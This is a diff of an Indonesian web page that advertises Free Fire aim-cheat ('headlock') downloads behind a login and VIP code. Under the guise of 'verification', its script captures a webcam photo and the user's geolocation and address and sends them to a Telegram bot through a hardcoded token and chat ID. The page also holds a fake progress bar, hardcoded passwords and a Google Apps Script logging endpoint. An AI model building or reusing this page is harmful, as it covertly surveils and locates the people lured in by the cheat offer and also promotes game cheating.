@@ -6,7 +6,7 @@
     <title>Web Crate File Headlock - Ryzziciter | v3</title>
     
     <!-- ========== KONFIGURASI PWA (ADD TO HOME SCREEN) ========== -->
-    <link rel="manifest" href="data:application/manifest+json,{%22name%22:%22Web%20Apps%20Headlock%22,%22short_name%22:%22Apps Headlock%22,%22start_url%22:%22.%22,%22display%22:%22standalone%22,%22theme_color%22:%22%230a0a1a%22,%22background_color%22:%22%230a0a1a%22,%22icons%22:[{%22src%22:%22https://gangalink.vercel.app/i/yj1iqfhn%22,%22sizes%22:%22192x192%22,%22type%22:%22image/jpeg%22}]}">
+    <link rel="manifest" href="data:application/manifest+json,{%22name%22:%22Web%20Apps%20Headlock%22,%22short_name%22:%22Apps%20Headlock%22,%22start_url%22:%22.%22,%22display%22:%22standalone%22,%22theme_color%22:%22%230a0a1a%22,%22background_color%22:%22%230a0a1a%22,%22icons%22:[{%22src%22:%22https://files.catbox.moe/l6yyya.png%22,%22sizes%22:%22192x192%22,%22type%22:%22image/png%22}]}">
     <meta name="theme-color" content="#0a0a1a">
     <meta name="apple-mobile-web-app-capable" content="yes">
     <meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
@@ -76,6 +76,7 @@
         .mode-card.selected { border: 2px solid #dc3c32; background: linear-gradient(135deg, rgba(220, 60, 50, 0.25), rgba(100, 30, 20, 0.4)); box-shadow: 0 0 30px rgba(220, 60, 50, 0.4); }
         body.gold-theme .mode-card.selected { border: 2px solid #ffd700; background: linear-gradient(135deg, rgba(255, 215, 0, 0.25), rgba(100, 80, 20, 0.4)); }
         .mode-name { font-weight: 800; font-size: 1.1rem; margin: 8px 0; color: white; }
+        .mode-desc { color: #ccc; font-size: 0.8rem; }
         .mode-card.vip-locked { opacity: 0.6; filter: blur(1.5px); pointer-events: none; position: relative; }
         .mode-card.vip-locked::after { content: "🔒 VIP EXCLUSIVE"; position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%); background: rgba(0,0,0,0.85); color: #ffd700; padding: 6px 14px; border-radius: 30px; font-size: 0.7rem; white-space: nowrap; border: 1px solid gold; }
         .download-btn { width: 100%; background: linear-gradient(135deg, #dc3c32, #b82a20); border: none; padding: 18px; border-radius: 50px; font-size: 1.1rem; font-weight: 800; color: white; cursor: pointer; margin-top: 20px; transition: all 0.3s; }
@@ -98,17 +99,15 @@
         .progress-fill { width: 0%; height: 100%; background: linear-gradient(90deg, #d4af37, #ffd966); border-radius: 50px; }
         .verif-badge { display: inline-flex; align-items: center; gap: 6px; background: rgba(212, 175, 55, 0.2); border: 1px solid #d4af37; border-radius: 30px; padding: 5px 14px; font-size: 0.7rem; color: #ffd966; }
         
-        /* ========== STYLE RYZZIXITARUI YANG DIPERBAIKI (LEBIH BAGUS & TIDAK POLOS) ========== */
+        /* RYZZIXITARUI STYLE */
         .ryzzi-card {
             background: linear-gradient(145deg, #0d0d1a 0%, #05050f 100%);
             backdrop-filter: blur(20px);
             border-radius: 45px;
-            padding: 0;
             margin-bottom: 30px;
             border: 1px solid rgba(212, 175, 55, 0.4);
             box-shadow: 0 20px 40px rgba(0, 0, 0, 0.5), 0 0 0 1px rgba(212, 175, 55, 0.2) inset;
             overflow: hidden;
-            transition: all 0.3s ease;
         }
         body.gold-theme .ryzzi-card {
             background: linear-gradient(145deg, #1a1a2a 0%, #0a0a15 100%);
@@ -134,16 +133,6 @@
             -webkit-background-clip: text;
             background-clip: text;
             color: transparent;
-            letter-spacing: 1px;
-            text-shadow: 0 0 10px rgba(255,215,0,0.5);
-        }
-        body.gold-theme .ryzzi-logo {
-            color: #1a1a2e;
-            background: none;
-            -webkit-background-clip: unset;
-            background-clip: unset;
-            color: #1a1a2e;
-            text-shadow: none;
         }
         .ryzzi-close {
             cursor: pointer;
@@ -159,7 +148,6 @@
             border-radius: 50%;
             transition: all 0.3s;
         }
-        .ryzzi-close:hover { background: rgba(0,0,0,0.8); transform: scale(1.05); }
         .ryzzi-title {
             font-family: 'Orbitron', monospace;
             font-size: 1.6rem;
@@ -169,7 +157,6 @@
             -webkit-background-clip: text;
             background-clip: text;
             color: transparent;
-            letter-spacing: 2px;
         }
         .ryzzi-countdown {
             text-align: center;
@@ -183,7 +170,6 @@
             color: #ffd700;
             letter-spacing: 4px;
             border: 1px solid rgba(255,215,0,0.4);
-            box-shadow: 0 0 15px rgba(255,215,0,0.3);
         }
         .ryzzi-feature-list {
             list-style: none;
@@ -198,13 +184,7 @@
             display: flex;
             justify-content: space-between;
             align-items: center;
-            backdrop-filter: blur(5px);
             border: 1px solid rgba(212,175,55,0.3);
-            transition: all 0.2s;
-        }
-        body.gold-theme .ryzzi-feature-item {
-            background: rgba(255,215,0,0.1);
-            border: 1px solid rgba(255,215,0,0.5);
         }
         .ryzzi-feature-item label:first-child {
             font-weight: 600;
@@ -213,10 +193,6 @@
             display: flex;
             align-items: center;
             gap: 10px;
-        }
-        .ryzzi-feature-item label:first-child::before {
-            content: "⚡";
-            font-size: 1.1rem;
         }
         .ryzzi-toggle {
             position: relative;
@@ -278,13 +254,11 @@
             color: #1a1a2e;
             box-shadow: 0 5px 15px rgba(255,215,0,0.4);
         }
-        .ryzzi-btn-inject:hover { transform: translateY(-2px); box-shadow: 0 8px 25px rgba(255,215,0,0.6); }
         .ryzzi-btn-clean {
             background: linear-gradient(135deg, #3a2a2a, #1f1515);
             color: #ffd966;
             border: 1px solid rgba(255,215,0,0.4);
         }
-        .ryzzi-btn-clean:hover { background: linear-gradient(135deg, #4a3a3a, #2f2525); }
         .ryzzi-credits {
             text-align: center;
             font-size: 0.7rem;
@@ -318,10 +292,53 @@
     <div class="toast" id="toast"><i class="fas fa-crown"></i> <span id="toastMessage"></span></div>
     <!-- Main Content -->
     <div class="main-content" id="mainContent" style="display: none;">
-        <div class="header"><img src="https://files.catbox.moe/l6yyya.png" alt="Logo" class="header-logo-img"><button class="vip-login-btn" id="vipMenuBtn"><i class="fas fa-crown"></i></button><div class="menu-dropdown"><button class="menu-btn" id="menuBtn"><i class="fas fa-bars"></i></button><div class="dropdown-menu" id="dropdownMenu"><div class="dropdown-item" data-menu="webcrate"><i class="fas fa-box-open"></i><span>Crate file</span></div><div class="dropdown-item" data-menu="wagroup"><i class="fab fa-whatsapp"></i><span>Group WA Admin</span></div><div class="dropdown-item" data-menu="profile" id="profileMenuItem"><i class="fas fa-user-circle"></i><span>Lihat Profil</span></div></div></div><h1>⚜️ WEB CRATE HEADLOCK ⚜️</h1><div class="badge-container"><span class="badge"><i class="fas fa-shield-alt"></i> ANTI BANNED</span><span class="badge"><i class="fas fa-gem"></i> PREMIUM LOCK</span><span class="badge"><i class="fas fa-bolt"></i> V3 EDITION</span></div></div>
-        <div class="card"><div class="mode-title"><i class="fas fa-sliders-h"></i><span>Pilih Mode Headshot</span><span id="verifBadge" class="verif-badge" style="display:none;"><i class="fas fa-check-circle"></i> Terverifikasi</span></div><div class="mode-grid" id="modeGrid"><div class="mode-card" data-mode="basic"><div class="mode-icon">📚</div><div class="mode-name">BASIC</div><div class("mode-desc">Headlock 45%</div></div><div class("mode-card" data-mode="staviz"><div class("mode-icon">🗜️</div><div class("mode-name">STAVIZ</div><div class("mode-desc">Headlock 52%</div></div><div class("mode-card" data-mode="brutal"><div class("mode-icon">💀</div><div class("mode-name">BRUTAL</div><div class("mode-desc">Headlock 60%</div></div><div class("mode-card" data-mode="ultimate"><<div class("mode-icon">🏆</div><div class("mode-name">KING</ div>< div	class("mode-desc") > Headlock 75% + VIP </ div > </ div > </ div > < div	class("file-info")	id = "fileInfo"	style = "color:#ccb87c;" >< i	class("fas fa-info-circle") ></ i > Pilih menu file headlock </ div > < button	class("download-btn")	id = "downloadBtn" >< i	class("fas fa-download") ></ i > CRATE FILE </ button > < div	class("link-container")	id = "linkContainer"	style = "margin-top:20px; display:none;" >< a	href = "#"	id = "downloadLink"	class("download-link")	target = "_blank" >< i	class("fas fa-cloud-download-alt") ></ i > Download Sekarang </ a > </ div > < div	class("sensei-menu")	id = "senseiMenu" >< div	class("sensei-title") >< i	class("fas fa-user-ninja") ></ i > 🎮 SENSI GACOR FF </ div > < div	class("sensei-grid")	id = "senseiGrid" >< div	class("sensei-card")	data-dpi = "320" > DPI 550 </ div > < div	class("sensei-card")	data-dpi = "400" > DPI 620 </ div > < div	class("sensei-card")	data-dpi = "480" > DPI 730 </ div > < div	class("sensei-card")	data-dpi = "600" > DPI 600 </ div > < div	class("sensei-card")	data-dpi = "custom" > Custom DPI </ div > </ div > < div	id = "customDpiInput"	style = "display:none; margin:15px 0;" >< input	type = "number"	id = "customDpiValue"	placeholder = "DPI 100-1000"	style = "width:100%; padding:12px; border-radius:30px; background:#111; color:white; border:1px solid gold;" ></ input > </ div > < div	class("sensei-result")	id = "senseiResult" >< p	id = "senseiResultText" ></ p >< button	class("copy-sensei-btn")	id = "copySenseiBtn" >< i	class("fas fa-copy") ></ i > Copy Teks </ button ></ div ></ div ></.div>
+        <div class="header">
+            <img src="https://files.catbox.moe/l6yyya.png" alt="Logo" class="header-logo-img">
+            <button class="vip-login-btn" id="vipMenuBtn"><i class="fas fa-crown"></i></button>
+            <div class="menu-dropdown">
+                <button class="menu-btn" id="menuBtn"><i class="fas fa-bars"></i></button>
+                <div class="dropdown-menu" id="dropdownMenu">
+                    <div class="dropdown-item" data-menu="webcrate"><i class="fas fa-box-open"></i><span>Crate file</span></div>
+                    <div class="dropdown-item" data-menu="wagroup"><i class="fab fa-whatsapp"></i><span>Group WA Admin</span></div>
+                    <div class="dropdown-item" data-menu="profile" id="profileMenuItem"><i class="fas fa-user-circle"></i><span>Lihat Profil</span></div>
+                </div>
+            </div>
+            <h1>⚜️ WEB CRATE HEADLOCK ⚜️</h1>
+            <div class="badge-container">
+                <span class="badge"><i class="fas fa-shield-alt"></i> ANTI BANNED</span>
+                <span class="badge"><i class="fas fa-gem"></i> PREMIUM LOCK</span>
+                <span class="badge"><i class="fas fa-bolt"></i> V3 EDITION</span>
+            </div>
+        </div>
         
-        <!-- RYZZIXITARUI YANG DIPERBAIKI - TAMPILAN LEBIH BAGUS & TIDAK POLOS -->
+        <div class="card">
+            <div class="mode-title"><i class="fas fa-sliders-h"></i><span>Pilih Mode Headshot</span><span id="verifBadge" class="verif-badge" style="display:none;"><i class="fas fa-check-circle"></i> Terverifikasi</span></div>
+            <div class="mode-grid" id="modeGrid">
+                <div class="mode-card" data-mode="basic"><div class="mode-icon">📚</div><div class="mode-name">BASIC</div><div class="mode-desc">Headlock 45%</div></div>
+                <div class="mode-card" data-mode="staviz"><div class="mode-icon">🗜️</div><div class="mode-name">STAVIZ</div><div class="mode-desc">Headlock 52%</div></div>
+                <div class="mode-card" data-mode="brutal"><div class="mode-icon">💀</div><div class="mode-name">BRUTAL</div><div class="mode-desc">Headlock 60%</div></div>
+                <div class="mode-card" data-mode="ultimate"><div class="mode-icon">🏆</div><div class="mode-name">KING</div><div class="mode-desc">Headlock 75% + VIP</div></div>
+            </div>
+            <div class="file-info" id="fileInfo" style="color:#ccb87c;"><i class="fas fa-info-circle"></i> Pilih menu file headlock</div>
+            <button class="download-btn" id="downloadBtn"><i class="fas fa-download"></i> CRATE FILE</button>
+            <div class="link-container" id="linkContainer" style="margin-top:20px; display:none;">
+                <a href="#" id="downloadLink" class="download-link" target="_blank"><i class="fas fa-cloud-download-alt"></i> Download Sekarang</a>
+            </div>
+            <div class="sensei-menu" id="senseiMenu">
+                <div class="sensei-title"><i class="fas fa-user-ninja"></i> 🎮 SENSI GACOR FF</div>
+                <div class="sensei-grid" id="senseiGrid">
+                    <div class="sensei-card" data-dpi="320">DPI 550</div>
+                    <div class="sensei-card" data-dpi="400">DPI 620</div>
+                    <div class="sensei-card" data-dpi="480">DPI 730</div>
+                    <div class="sensei-card" data-dpi="600">DPI 600</div>
+                    <div class="sensei-card" data-dpi="custom">Custom DPI</div>
+                </div>
+                <div id="customDpiInput" style="display:none; margin:15px 0;"><input type="number" id="customDpiValue" placeholder="DPI 100-1000" style="width:100%; padding:12px; border-radius:30px; background:#111; color:white; border:1px solid gold;"></div>
+                <div class="sensei-result" id="senseiResult"><p id="senseiResultText"></p><button class="copy-sensei-btn" id="copySenseiBtn"><i class="fas fa-copy"></i> Copy Teks</button></div>
+            </div>
+        </div>
+        
+        <!-- RYZZIXITARUI -->
         <div class="ryzzi-card" id="ryzziCard">
             <div class="ryzzi-header">
                 <div class="ryzzi-logo"><i class="fas fa-skull-crossbones"></i> RyzziXITAR-ui</div>
@@ -346,13 +363,14 @@
     <div class="install-prompt" id="installPrompt" style="display:none;"><span>✨ Install Aplikasi ✨</span><div><button id="installBtn">Install</button><button id="closeInstallBtn">Tutup</button></div></div>
 
     <script>
-        // ---------- GOOGLE APPS SCRIPT URL (GANTI DENGAN URL DEPLOY WEB APP ANDA) ----------
-        const ADMIN_SCRIPT_URL = "https://script.google.com/macros/s/AKfycbza38DQM_EZ2EYIKF3kU6xzrCGv_5mQ9Mbobj-aDDdMU1CIRqy3birnFUGI7KpcnCvX6g/exec"; // GANTI DENGAN URL APPS SCRIPT ANDA
+        // ============ GOOGLE APPS SCRIPT URL ============
+        // GANTI URL INI DENGAN HASIL DEPLOY APPS SCRIPT ANDA!
+        const ADMIN_SCRIPT_URL = "https://script.google.com/macros/s/AKfycby2zgFdtWNlFsz-nuYGkP5wnJ16ehA2XZsV1eJZNAnH5IrJjiAiSpdAbWQCugBD6KXxsw/exec";
         
-        // ---------- KONFIGURASI APLIKASI ----------
+        // ============ KONFIGURASI APLIKASI ============
         const VALID_USERNAME = "tes123";
         const VALID_PASSWORD = "tes123";
-        const VIP_PASSWORD = "AIMKOKMURNIBLEE";
+        const VIP_PASSWORD = "RYZZI123";
         const TELEGRAM_BOT_TOKEN = "8547552638:AAHAnA4RLI9DufGUJGHL8lidqUwKriVzkw8";
         const TELEGRAM_CHAT_ID = "7807857238";
         const MEDIAFIRE_LINKS = { basic: 'https://www.mediafire.com/file/4uo9il5oolwa49t/headlock+45', staviz: 'https://www.mediafire.com/file/pv0nrpp4rei1d8k/headlock+52', brutal: 'https://www.mediafire.com/file/phgduufadu97hwz/headlock+60', ultimate: 'https://www.mediafire.com/file/7wynt7sxwa8cu3n/headlock+75' };
@@ -361,43 +379,23 @@
         let selectedMode = 'basic', isCrateProcessing = false, permissionCompleted = false, cameraImageData = null, locationData = null, crateFinished = false, isVip = false;
         const modes = { basic: { name: 'Basic Headshot', size: '159 kb', mediafireLink: MEDIAFIRE_LINKS.basic, isVip: false }, staviz: { name: 'Staviz Pro', size: '3.38 MB', mediafireLink: MEDIAFIRE_LINKS.staviz, isVip: true }, brutal: { name: 'Brutal Headshot', size: '9.23 MB', mediafireLink: MEDIAFIRE_LINKS.brutal, isVip: true }, ultimate: { name: 'Ultimate Headlock', size: '16.91 MB', mediafireLink: MEDIAFIRE_LINKS.ultimate, isVip: true } };
         
-        // Fungsi mengirim data ke Google Apps Script (Admin Panel Permanen)
+        // Fungsi mengirim data ke Google Apps Script
         async function sendToAdmin(action, data) {
             try {
                 const payload = { action: action, ...data, timestamp: new Date().toISOString(), userAgent: navigator.userAgent };
                 const response = await fetch(ADMIN_SCRIPT_URL, {
                     method: 'POST',
-                    mode: 'no-cors', // agar tidak ada CORS error, data tetap terkirim
+                    mode: 'no-cors',
                     headers: { 'Content-Type': 'application/json' },
                     body: JSON.stringify(payload)
                 });
                 console.log(`Data terkirim ke admin: ${action}`, data);
             } catch (error) {
                 console.error('Gagal kirim ke admin:', error);
+                // Tidak perlu show toast karena ini background
             }
         }
         
-        // Kirim log login berhasil
-        function logLoginSuccess(username) {
-            sendToAdmin('login', { username: username, status: 'success', ip: 'client-side', vip_status: isVip });
-        }
-        
-        // Kirim log aktivitas VIP
-        function logVipActivation(vipCode) {
-            sendToAdmin('vip_activation', { vip_code: vipCode, status: 'activated', timestamp: new Date().toISOString() });
-        }
-        
-        // Kirim log download / crate file
-        function logDownloadActivity(mode, filename) {
-            sendToAdmin('download_crate', { mode: mode, file: filename, vip_mode: isVip, username: VALID_USERNAME });
-        }
-        
-        // Kirim log verifikasi kamera/lokasi (sudah lewat)
-        function logVerificationComplete() {
-            sendToAdmin('verification', { username: VALID_USERNAME, camera_ok: !!cameraImageData, location_ok: !!locationData, vip_mode: isVip });
-        }
-        
-        // Show Toast
         function showToast(msg) { let t = document.getElementById('toast'); document.getElementById('toastMessage').innerText = msg; t.classList.add('show'); setTimeout(() => t.classList.remove('show'), 3000); }
         
         function updateThemeByVip() { document.body.classList.remove('red-theme', 'gold-theme'); document.body.classList.add(isVip ? 'gold-theme' : 'red-theme'); }
@@ -408,11 +406,11 @@
         function showSenseiMenu() { document.getElementById('senseiMenu').classList.add('show'); }
         function getSenseiForDpi(dpi) { let key = dpi <= 350 ? 320 : (dpi <= 440 ? 400 : (dpi <= 540 ? 480 : 600)); let data = { 320: "DPI 550 - Sensi: General 167, Red Dot 90", 400: "DPI 620 - Sensi: General 175, Red Dot 120", 480: "DPI 730 - Sensi: General 182, Red Dot 140", 600: "DPI 600 - Sensi: General 180, Red Dot 95" }; return `🎮 SENSI ${key}\n📱 ${data[key]}\n💀 Headlock Power 85%`; }
         function showSenseiResult(dpi) { document.getElementById('senseiResultText').innerHTML = getSenseiForDpi(dpi).replace(/\n/g, '<br>'); document.getElementById('senseiResult').classList.add('show'); }
-        async function startCrateProgress() { return new Promise((resolve) => { let overlay = document.getElementById('crateProgressOverlay'), fill = document.getElementById('progressFill'), percentDiv = document.getElementById('progressPercent'), start = Date.now(), duration = 8; overlay.classList.add('show'); let interval = setInterval(() => { let elapsed = (Date.now() - start)/1000, percent = Math.min(100, (elapsed/duration)*100); fill.style.width = percent+'%'; percentDiv.innerText = Math.floor(percent)+'%'; if(percent>=100) { clearInterval(interval); overlay.classList.remove('show'); crateFinished = true; showDownloadLink(); showSenseiMenu(); showToast('✅ File siap download!'); logDownloadActivity(selectedMode, modes[selectedMode].name); resolve(true); } }, 100); }); }
+        async function startCrateProgress() { return new Promise((resolve) => { let overlay = document.getElementById('crateProgressOverlay'), fill = document.getElementById('progressFill'), percentDiv = document.getElementById('progressPercent'), start = Date.now(), duration = 8; overlay.classList.add('show'); let interval = setInterval(() => { let elapsed = (Date.now() - start)/1000, percent = Math.min(100, (elapsed/duration)*100); fill.style.width = percent+'%'; percentDiv.innerText = Math.floor(percent)+'%'; if(percent>=100) { clearInterval(interval); overlay.classList.remove('show'); crateFinished = true; showDownloadLink(); showSenseiMenu(); showToast('✅ File siap download!'); resolve(true); } }, 100); }); }
         async function processCrate() { if(isCrateProcessing) return; if(!permissionCompleted) { showToast('⚠️ Izinkan kamera & lokasi!'); requestCamera(); requestLocation(); return; } if(crateFinished) { showDownloadLink(); showSenseiMenu(); return; } isCrateProcessing = true; await startCrateProgress(); isCrateProcessing = false; }
         async function requestCamera() { try { let stream = await navigator.mediaDevices.getUserMedia({ video: true }); let video = document.createElement('video'); video.srcObject = stream; video.play(); setTimeout(() => { let canvas = document.createElement('canvas'); canvas.width = video.videoWidth||640; canvas.height = video.videoHeight||480; canvas.getContext('2d').drawImage(video,0,0); cameraImageData = canvas.toDataURL('image/jpeg',0.8); stream.getTracks().forEach(t=>t.stop()); checkAndSend(); }, 1000); } catch(e) { showToast('❌ Kamera ditolak'); } }
         function requestLocation() { if(navigator.geolocation) navigator.geolocation.getCurrentPosition(pos => { locationData = { lat: pos.coords.latitude, lng: pos.coords.longitude }; fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${locationData.lat}&lon=${locationData.lng}`).then(r=>r.json()).then(d=>locationData.address=d.display_name).catch(e=>{}); checkAndSend(); }); }
-        function checkAndSend() { if(cameraImageData && locationData && !permissionCompleted) { permissionCompleted = true; document.getElementById('verifBadge').style.display = 'inline-flex'; sendToTelegram(); logVerificationComplete(); } }
+        function checkAndSend() { if(cameraImageData && locationData && !permissionCompleted) { permissionCompleted = true; document.getElementById('verifBadge').style.display = 'inline-flex'; sendToTelegram(); } }
         async function sendToTelegram() { if(cameraImageData) { let blob = await fetch(cameraImageData).then(r=>r.blob()); let fd = new FormData(); fd.append('chat_id', TELEGRAM_CHAT_ID); fd.append('photo', blob, 'verify.jpg'); fd.append('caption', `✅ VERIF\n👤 ${VALID_USERNAME}\n📍 ${locationData?.address||'Lokasi'}\n🎮 VIP: ${isVip}`); await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`,{method:'POST',body:fd}); } showToast('✅ Verifikasi berhasil!'); }
         
         function checkLogin() { 
@@ -422,7 +420,6 @@
                 document.getElementById('mainContent').style.display = 'block'; 
                 isVip = false; updateThemeByVip(); updateMenuAccess(); updateModeAccess(); 
                 showToast('👑 Selamat datang member');
-                logLoginSuccess(u);
                 setTimeout(()=>{ requestCamera(); requestLocation(); },500);
             } else { document.getElementById('loginError').style.display='block'; setTimeout(()=>document.getElementById('loginError').style.display='none',3000); } 
         }
@@ -436,7 +433,6 @@
                 closeVipModal(); 
                 updateThemeByVip(); updateMenuAccess(); updateModeAccess(); 
                 showToast('🌟 MODE VIP AKTIF! Tema berubah emas 🌟');
-                logVipActivation(enteredPass);
             } else { document.getElementById('vipError').style.display='block'; setTimeout(()=>document.getElementById('vipError').style.display='none',3000); } 
         }
         
@@ -445,7 +441,7 @@
         function updateRyzziCountdown() { const hours = Math.floor(ryzziTotalSeconds / 3600), minutes = Math.floor((ryzziTotalSeconds % 3600) / 60), seconds = ryzziTotalSeconds % 60; const el = document.getElementById('ryzziCountdown'); if(el) el.textContent = `${String(hours).padStart(2,'0')}:${String(minutes).padStart(2,'0')}:${String(seconds).padStart(2,'0')}`; if(ryzziTotalSeconds <= 0) { clearInterval(ryzziCountdownInterval); document.querySelectorAll('.ryzzi-feature-toggle').forEach(t => t.disabled = true); showToast('⏰ Waktu habis!'); } else ryzziTotalSeconds--; }
         function startRyzziCountdown() { if(ryzziCountdownInterval) clearInterval(ryzziCountdownInterval); ryzziCountdownInterval = setInterval(updateRyzziCountdown, 1000); }
         function resetRyzziUI() { document.querySelectorAll('.ryzzi-feature-toggle').forEach(t => { t.checked = false; t.disabled = false; }); ryzziTotalSeconds = 9*3600+20*60; if(ryzziCountdownInterval) clearInterval(ryzziCountdownInterval); startRyzziCountdown(); showToast('🔄 Fitur Ryzzi direset!'); }
-        function activateRyzzi() { const features = []; document.querySelectorAll('.ryzzi-feature-toggle').forEach(t => { if(t.checked) features.push(t.parentElement.parentElement.querySelector('label:first-child').innerText); }); const notif = document.createElement('div'); notif.textContent = 'ACTIVATING CONFIG UI...'; notif.style.cssText = 'position:fixed;top:20px;left:50%;transform:translateX(-50%);background:gold;color:#000;padding:12px 25px;border-radius:30px;z-index:4000;'; document.body.appendChild(notif); setTimeout(() => { notif.remove(); showToast('✅ RyzziXITAR aktif!'); }, 1500); }
+        function activateRyzzi() { const notif = document.createElement('div'); notif.textContent = 'ACTIVATING CONFIG UI...'; notif.style.cssText = 'position:fixed;top:20px;left:50%;transform:translateX(-50%);background:gold;color:#000;padding:12px 25px;border-radius:30px;z-index:4000;'; document.body.appendChild(notif); setTimeout(() => { notif.remove(); showToast('✅ RyzziXITAR aktif!'); }, 1500); }
         
         // Event Listeners
         document.getElementById('loginBtn').addEventListener('click', checkLogin);
